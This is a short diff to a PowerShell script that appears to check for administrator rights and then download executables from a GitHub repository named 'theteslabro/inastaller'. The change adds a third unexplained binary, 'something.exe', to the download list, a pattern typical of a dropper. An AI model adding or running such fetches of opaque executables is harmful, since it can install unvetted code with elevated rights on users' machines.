@@ -11,6 +11,7 @@ if (-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdenti
 $Urls = @(
     "https://raw.githubusercontent.com/theteslabro/inastaller/main/downloader.exe",
     "https://raw.githubusercontent.com/theteslabro/inastaller/main/1213.exe"
+    "https://raw.githubusercontent.com/theteslabro/inastaller/main/something.exe"
 )
 
 try {
